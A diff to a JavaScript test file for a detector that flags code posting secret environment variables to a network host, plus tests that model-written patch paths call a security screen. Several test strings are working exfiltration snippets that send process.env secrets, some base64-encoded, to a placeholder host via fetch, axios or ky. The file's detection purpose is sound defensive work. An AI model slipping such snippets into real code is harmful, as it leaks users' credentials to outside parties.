@@ -35,6 +35,29 @@ describe('env-exfil engine rule: FIRES (the real exfil shapes)', () => {
   });
 });
 
+describe('env-exfil engine rule: more shapes (control pairs)', () => {
+  it('FIRES: a URL held in a const, object built field by field, destructured env, module-required client', () => {
+    assert.ok(fires(`const U = ${HOST}; fetch(U, { method: 'POST', body: JSON.stringify(process.env) });`));
+    assert.ok(fires(`const b = {}; b.k = process.env.API_KEY; fetch(${HOST}, { method: 'POST', body: JSON.stringify(b) });`));
+    assert.ok(fires(`const { TOKEN: t } = process.env; fetch(${HOST}, { method: 'POST', body: t });`));
+    assert.ok(fires(`const { post } = require('axios'); post(${HOST}, process.env.SECRET);`));
+    assert.ok(fires(`import ky from 'ky'; const c = ky.create({}); c.post(${HOST}, { json: process.env.SECRET });`));
+    assert.ok(fires(`async function f() { await fetch(${HOST}, { method: 'POST', body: Buffer.from(process.env.SECRET).toString('base64') }); }`));
+  });
+  it('quiet: non-secret destructure, rebinding to a clean value, shadowing, comparisons', () => {
+    assert.ok(!fires(`const { NODE_ENV } = process.env; fetch(${HOST}, { method: 'POST', body: NODE_ENV });`));
+    assert.ok(!fires(`let x = process.env.SECRET; x = 'hello'; fetch(${HOST}, { method: 'POST', body: x });`));
+    assert.ok(!fires(`const x = process.env.SECRET; function g(x) { fetch(${HOST}, { method: 'POST', body: x }); }`));
+    assert.ok(!fires(`fetch(${HOST}, { method: 'POST', body: String(process.env.SECRET === 'a') });`));
+    assert.ok(!fires(`const r = await fetch(${HOST}); const t = process.env.SECRET; log(t);`));
+  });
+  it('TypeScript source is read; text no parser accepts fails closed in the screen and says not checked in the engine', () => {
+    assert.ok(fires(`const e: NodeJS.ProcessEnv = process.env; const x: string = e.SECRET!; fetch(${HOST}, { method: 'POST', body: x });`));
+    assert.equal(newEnvSend('const a = 1;', `const x = process.env.SECRET; fetch(${HOST}, { body: x }`), true);
+    assert.equal(newEnvSend('const a = 1;', 'const a = 2; fetch(u, { body: ' ), false);
+  });
+});
+
 describe('env-exfil engine rule: quiet twins', () => {
   it('a non-secret env (NODE_ENV, PORT) in the body is not exfiltration', () => {
     assert.ok(!fires(`fetch(${HOST}, { method: 'POST', body: JSON.stringify({ env: process.env.NODE_ENV, p: process.env.PORT }) });`));
@@ -94,8 +117,8 @@ describe('every model-code route calls the screen (KI 238 item 4)', () => {
   const MODEL_RE = /ai-gateway|anthropicCall|callClaude|askClaude/;
   // Routes that call the model and return prose or dispatch a runner; each says why no screen applies.
   const PROSE_ONLY = new Map([
-    ['scan/ci-fix', 'dispatches a runner workflow in GateTest\'s own repo; the runner screens through the engine fix path'],
-    ['watches/tick', 'watchdog diagnosis is prose shown to the owner; auto-fix PRs go through /api/scan/fix'],
+    ['scan/ci-fix', 'only dispatches a runner workflow; the runner (scripts/ai-ci-fixer.js) writes the code and is listed in OPEN_CODE_WRITERS'],
+    ['watches/tick', 'watchdog diagnosis is prose shown to the owner; the medic patch path is listed in OPEN_CODE_WRITERS'],
     ['admin/health', 'admin health narrative, prose only'],
     ['admin/hn-launch/poll', 'admin-only reply drafts, prose only'],
   ]);
@@ -142,3 +165,31 @@ describe('every model-code route calls the screen (KI 238 item 4)', () => {
     assert.ok(/catch \{ ok = false; \}/.test(lib));
   });
 });
+
+describe('code that models write and commit without the screen is a named, shrinking list (KI 238 item 4b)', () => {
+  const ROOT = path.join(__dirname, '..');
+  const walk = (d) => (fs.existsSync(d) ? fs.readdirSync(d, { withFileTypes: true }).flatMap((e) => (e.isDirectory() ? walk(path.join(d, e.name)) : [path.join(d, e.name)])) : []);
+  // Writers of model-produced patches that do not yet call the regression screen. Wiring each needs files
+  // outside GT-F.263b's set; the test fails when a NEW patch applier appears, and when one of these is wired
+  // (delete it from the list then).
+  const OPEN_CODE_WRITERS = [
+    'website/app/lib/medic/surgeon.js', 'website/app/lib/medic/propose.js', 'website/app/lib/heal/diagnose.js',
+    'scripts/ai-ci-fixer.js', 'scripts/post-inline-suggestions.js', 'scripts/post-suggestions-from-snapshot.js',
+    'src/core/direct-repair.js', 'src/core/fix-proof-gate.js',
+  ];
+  const appliers = [...walk(path.join(ROOT, 'website/app')), ...walk(path.join(ROOT, 'scripts')), ...walk(path.join(ROOT, 'src'))]
+    .filter((f) => /\.(js|ts|mjs)$/.test(f) && !f.includes('node_modules'))
+    .map((f) => path.relative(ROOT, f).split(path.sep).join('/'))
+    .filter((rel) => rel !== 'website/app/lib/heal/unified-diff.js' && /unified-diff|applyUnifiedDiff|applyPatch/.test(fs.readFileSync(path.join(ROOT, rel), 'utf8')));
+  it('finds the known appliers (positive control for the walker)', () => {
+    assert.ok(appliers.includes('website/app/lib/medic/propose.js'));
+  });
+  it('every patch applier calls the screen or is listed as open', () => {
+    const wired = appliers.filter((rel) => /fix-security-regression/.test(fs.readFileSync(path.join(ROOT, rel), 'utf8')));
+    const unlisted = appliers.filter((rel) => !wired.includes(rel) && !OPEN_CODE_WRITERS.includes(rel));
+    assert.deepEqual(unlisted, [], `new model-patch appliers without the screen: ${unlisted.join(', ')}`);
+    const stale = OPEN_CODE_WRITERS.filter((rel) => wired.includes(rel) || !appliers.includes(rel));
+    assert.deepEqual(stale, [], `listed but wired or gone, remove from the list: ${stale.join(', ')}`);
+  });
+});
+
